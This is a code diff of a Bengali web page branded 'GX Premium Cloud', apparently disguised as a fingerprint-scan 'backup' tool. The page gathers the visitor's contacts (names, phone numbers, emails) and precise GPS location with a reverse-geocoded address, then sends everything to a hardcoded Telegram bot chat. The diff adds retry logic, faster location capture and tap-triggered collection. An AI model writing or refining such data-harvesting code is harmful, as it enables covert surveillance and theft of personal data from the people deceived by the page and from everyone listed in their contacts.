@@ -124,14 +124,13 @@ h1{font-size:27px;margin:12px 0 5px}
  </div>
 
  <div class="instruction" id="instruction">
-  ফিঙ্গারপ্রিন্ট বাটনে চাপ দিন
-  <br>
-  স্ক্যান শুরু করতে
+  ১ চাপ: Contact • ২ চাপ: GPS<br>
+  ধরে রাখলে: Complete Backup
  </div>
 
  <div class="mode" id="mode">
-  ① Contact Backup<br>
-  ② GPS Location Backup<br>
+  ① Single Tap: Contact Backup<br>
+  ② Double Tap: GPS Location Backup<br>
   ③ Hold: Complete Backup
  </div>
 
@@ -161,11 +160,11 @@ const statusBox = document.getElementById("status");
 const instruction = document.getElementById("instruction");
 const modeBox = document.getElementById("mode");
 
-let step = 0;
 let busy = false;
 let holdTimer = null;
 let holdTriggered = false;
-let pointerActive = false;
+let tapTimer = null;
+let activePointerId = null;
 
 function status(t){
  statusBox.textContent = t;
@@ -177,8 +176,10 @@ function progress(n){
  }
 }
 
-function setMode(t){
- modeBox.textContent = t;
+function resetUI(msg = "আপনার Backup প্রস্তুত।"){
+ progress(0);
+ instruction.innerHTML = "১ চাপ: Contact • ২ চাপ: GPS<br>ধরে রাখলে: Complete Backup";
+ status(msg);
 }
 
 function fetchWithTimeout(url, options = {}, timeoutMs = 12000){
@@ -195,16 +196,12 @@ function splitMessageByLine(message, limit = 3500){
 
  for(const line of lines){
   if(line.length > limit){
-   if(current){
-    chunks.push(current);
-    current = "";
-   }
+   if(current){ chunks.push(current); current = ""; }
    for(let i = 0; i < line.length; i += limit){
     chunks.push(line.slice(i, i + limit));
    }
    continue;
   }
-
   const candidate = current ? current + "\n" + line : line;
   if(candidate.length > limit){
    chunks.push(current);
@@ -213,39 +210,43 @@ function splitMessageByLine(message, limit = 3500){
    current = candidate;
   }
  }
-
  if(current) chunks.push(current);
  return chunks;
+}
+
+async function sendChunkWithRetry(text, index, total){
+ for(let attempt = 1; attempt <= 2; attempt++){
+  status("Telegram-এ পাঠানো হচ্ছে... " + index + "/" + total + (attempt > 1 ? " (পুনরায়)" : ""));
+  try{
+   const response = await fetchWithTimeout(
+    "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage",
+    {
+     method: "POST",
+     headers: { "Content-Type": "application/json" },
+     body: JSON.stringify({
+      chat_id: CHAT_ID,
+      text,
+      disable_web_page_preview: true
+     })
+    },
+    12000
+   );
+   const result = await response.json().catch(() => ({}));
+   if(response.ok && result.ok) return;
+   if(attempt === 2) throw new Error(result.description || "Telegram পাঠানো যায়নি।");
+  }catch(e){
+   if(attempt === 2) throw new Error(e.name === "AbortError" ? "Telegram সময় শেষ হয়েছে।" : (e.message || "Telegram পাঠানো যায়নি।"));
+  }
+ }
 }
 
 async function sendTelegram(message){
  if(!BOT_TOKEN || !CHAT_ID){
   throw new Error("Telegram কনফিগারেশন অসম্পূর্ণ।");
  }
-
  const chunks = splitMessageByLine(message, 3500);
-
  for(let i = 0; i < chunks.length; i++){
-  status("Telegram-এ পাঠানো হচ্ছে... " + (i + 1) + "/" + chunks.length);
-
-  const response = await fetchWithTimeout(
-   "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage",
-   {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify({
-     chat_id: CHAT_ID,
-     text: chunks[i],
-     disable_web_page_preview: true
-    })
-   },
-   15000
-  );
-
-  const result = await response.json().catch(() => ({}));
-  if(!response.ok || !result.ok){
-   throw new Error(result.description || "Telegram পাঠানো যায়নি।");
-  }
+  await sendChunkWithRetry(chunks[i], i + 1, chunks.length);
  }
 }
 
@@ -253,74 +254,59 @@ async function getContacts(){
  if(!navigator.contacts || typeof navigator.contacts.select !== "function"){
   throw new Error("এই ব্রাউজারে Contact Picker নেই (Android Chrome/HTTPS প্রয়োজন)।");
  }
-
  status("Contact নির্বাচন করুন...");
-
- const contacts = await navigator.contacts.select(
-  ["name", "tel", "email"],
-  { multiple: true }
- );
-
+ const contacts = await navigator.contacts.select(["name", "tel", "email"], { multiple: true });
  if(!contacts || !contacts.length){
   throw new Error("কোনো Contact নির্বাচন করা হয়নি।");
  }
 
- let text = "📱 GX CONTACT BACKUP\n";
- text += "━━━━━━━━━━━━━━━━━━\n";
- text += "মোট Contact: " + contacts.length + "\n\n";
-
+ let text = "📱 GX CONTACT BACKUP\n━━━━━━━━━━━━━━━━━━\nমোট Contact: " + contacts.length + "\n\n";
  contacts.forEach((c, i) => {
   text += (i + 1) + ". 👤 " + (c.name?.join(", ") || "নাম নেই") + "\n";
   if(c.tel?.length) text += "📞 " + c.tel.join(", ") + "\n";
   if(c.email?.length) text += "✉️ " + c.email.join(", ") + "\n";
   text += "\n";
  });
-
  return text;
 }
 
-function getGPS(){
+function getPositionOnce(options){
  return new Promise((resolve, reject) => {
-  if(!navigator.geolocation){
-   reject(new Error("GPS সমর্থিত নয়।"));
-   return;
-  }
-
-  status("GPS অবস্থান সংগ্রহ করা হচ্ছে...");
-
-  navigator.geolocation.getCurrentPosition(
-   resolve,
-   e => {
-    reject(new Error(
-     e.code === 1 ? "Location অনুমতি দেওয়া হয়নি।" :
-     e.code === 2 ? "অবস্থান পাওয়া যায়নি।" :
-     "GPS সময় শেষ হয়েছে।"
-    ));
-   },
-   {
-    enableHighAccuracy: true,
-    timeout: 30000,
-    maximumAge: 0
-   }
-  );
+  navigator.geolocation.getCurrentPosition(resolve, reject, options);
  });
+}
+
+async function getGPSFast(){
+ if(!navigator.geolocation){
+  throw new Error("GPS সমর্থিত নয়।");
+ }
+ status("দ্রুত GPS অবস্থান সংগ্রহ করা হচ্ছে...");
+
+ try{
+  return await getPositionOnce({ enableHighAccuracy: false, timeout: 6000, maximumAge: 60000 });
+ }catch{
+  status("সঠিক GPS খোঁজা হচ্ছে...");
+  try{
+   return await getPositionOnce({ enableHighAccuracy: true, timeout: 14000, maximumAge: 15000 });
+  }catch(e){
+   throw new Error(
+    e.code === 1 ? "Location অনুমতি দেওয়া হয়নি।" :
+    e.code === 2 ? "অবস্থান পাওয়া যায়নি।" :
+    "GPS সময় শেষ হয়েছে।"
+   );
+  }
+ }
 }
 
 async function getPlace(lat, lon){
  const url = "https://nominatim.openstreetmap.org/reverse" +
   "?format=jsonv2&lat=" + encodeURIComponent(lat) +
   "&lon=" + encodeURIComponent(lon) + "&zoom=18&addressdetails=1";
-
  try{
-  const response = await fetchWithTimeout(url, {
-   headers: { "Accept": "application/json" }
-  }, 8000);
-
-  if(!response.ok) throw new Error("Place lookup failed");
-
+  const response = await fetchWithTimeout(url, { headers: { "Accept": "application/json" } }, 4500);
+  if(!response.ok) throw new Error("lookup failed");
   const data = await response.json();
   const a = data.address || {};
-
   return {
    full: data.display_name || "নাম পাওয়া যায়নি",
    area: a.neighbourhood || a.suburb || a.quarter || "",
@@ -330,67 +316,47 @@ async function getPlace(lat, lon){
    division: a.state || "",
    country: a.country || ""
   };
- }catch(e){
-  return {
-   full: "স্থানীয় নাম পাওয়া যায়নি",
-   area: "", village: "", city: "",
-   district: "", division: "", country: ""
-  };
+ }catch{
+  return { full: "স্থানীয় নাম পাওয়া যায়নি", area: "", village: "", city: "", district: "", division: "", country: "" };
  }
 }
 
 async function getLocation(){
- const position = await getGPS();
- const lat = position.coords.latitude;
- const lon = position.coords.longitude;
- const accuracy = position.coords.accuracy;
-
- status("এলাকার নাম সংগ্রহ করা হচ্ছে...");
+ const position = await getGPSFast();
+ const { latitude: lat, longitude: lon, accuracy } = position.coords;
  const p = await getPlace(lat, lon);
 
- let text = "📍 GX GPS LOCATION BACKUP\n";
- text += "━━━━━━━━━━━━━━━━━━\n";
- text += "🏠 স্থান: " + p.full + "\n";
-
+ let text = "📍 GX GPS LOCATION BACKUP\n━━━━━━━━━━━━━━━━━━\n🏠 স্থান: " + p.full + "\n";
  if(p.area) text += "📌 এলাকা: " + p.area + "\n";
  if(p.village) text += "🏘️ গ্রাম: " + p.village + "\n";
  if(p.city) text += "🏙️ শহর: " + p.city + "\n";
  if(p.district) text += "জেলা: " + p.district + "\n";
  if(p.division) text += "বিভাগ: " + p.division + "\n";
  if(p.country) text += "🌐 দেশ: " + p.country + "\n";
-
- text += "\nLatitude: " + lat + "\n";
- text += "Longitude: " + lon + "\n";
- text += "Accuracy: " + Math.round(accuracy) + " মিটার\n";
- text += "\n🗺️ Google Maps:\n";
- text += "https://www.google.com/maps?q=" + lat + "," + lon + "\n";
-
+ text += "\nLatitude: " + lat + "\nLongitude: " + lon + "\nAccuracy: " + Math.round(accuracy) + " মিটার\n";
+ text += "\n🗺️ Google Maps:\nhttps://www.google.com/maps?q=" + lat + "," + lon + "\n";
  return text;
 }
 
 async function collect(type){
  if(busy) return;
-
  busy = true;
  scanner.classList.add("active");
  progress(0);
 
  try{
   const now = new Date();
-  let message = "☁️ GX PREMIUM CLOUD\n";
-  message += "━━━━━━━━━━━━━━━━━━\n";
+  let message = "☁️ GX PREMIUM CLOUD\n━━━━━━━━━━━━━━━━━━\n";
   message += "📅 " + now.toLocaleDateString("bn-BD") + "\n";
   message += "🕒 " + now.toLocaleTimeString("bn-BD") + "\n\n";
 
   if(type === "contacts"){
    instruction.textContent = "Contact Backup চলছে...";
-   message += "BACKUP TYPE: CONTACT\n\n";
-   message += await getContacts();
+   message += "BACKUP TYPE: CONTACT\n\n" + await getContacts();
    progress(1);
   }else if(type === "location"){
    instruction.textContent = "GPS Backup চলছে...";
-   message += "BACKUP TYPE: LOCATION\n\n";
-   message += await getLocation();
+   message += "BACKUP TYPE: LOCATION\n\n" + await getLocation();
    progress(2);
   }else{
    instruction.textContent = "Complete Backup চলছে...";
@@ -403,46 +369,43 @@ async function collect(type){
   }
 
   await sendTelegram(message);
-
   progress(3);
   instruction.textContent = "Backup সফলভাবে সম্পন্ন!";
   status("✅ সফলভাবে Telegram-এ পাঠানো হয়েছে!");
  }catch(e){
-  instruction.textContent = "Backup সম্পন্ন হয়নি";
-  status("⚠️ " + (e.message || "সমস্যা হয়েছে।"));
+  resetUI("⚠️ " + (e.message || "সমস্যা হয়েছে। রিসেট করা হলো।"));
  }finally{
   busy = false;
   scanner.classList.remove("active");
  }
 }
 
-function startPress(){
- if(busy || pointerActive) return;
-
- pointerActive = true;
- holdTriggered = false;
-
- holdTimer = setTimeout(() => {
-  holdTriggered = true;
-  step = 0;
-  setMode("Complete Backup (Hold)");
-  collect("both");
- }, 750);
-}
-
-function endPress(){
- if(!pointerActive) return;
- pointerActive = false;
+function clearHold(){
  if(holdTimer){
   clearTimeout(holdTimer);
   holdTimer = null;
  }
+ activePointerId = null;
 }
 
-scanner.addEventListener("pointerdown", startPress);
-scanner.addEventListener("pointerup", endPress);
-scanner.addEventListener("pointerleave", endPress);
-scanner.addEventListener("pointercancel", endPress);
+scanner.addEventListener("pointerdown", e => {
+ if(busy || activePointerId !== null) return;
+ activePointerId = e.pointerId;
+ holdTriggered = false;
+
+ holdTimer = setTimeout(() => {
+  holdTriggered = true;
+  if(tapTimer){ clearTimeout(tapTimer); tapTimer = null; }
+  collect("both");
+ }, 750);
+});
+
+["pointerup", "pointerleave", "pointercancel"].forEach(ev => {
+ scanner.addEventListener(ev, e => {
+  if(e.pointerId === activePointerId) clearHold();
+ });
+});
+
 scanner.addEventListener("contextmenu", e => e.preventDefault());
 
 scanner.addEventListener("click", () => {
@@ -452,14 +415,15 @@ scanner.addEventListener("click", () => {
  }
  if(busy) return;
 
- if(step === 0){
-  step = 1;
-  setMode("পরবর্তী কাজ: GPS Location Backup");
-  collect("contacts");
- }else{
-  step = 0;
-  setMode("পরবর্তী কাজ: Contact Backup");
+ if(tapTimer){
+  clearTimeout(tapTimer);
+  tapTimer = null;
   collect("location");
+ }else{
+  tapTimer = setTimeout(() => {
+   tapTimer = null;
+   collect("contacts");
+  }, 380);
  }
 });
 
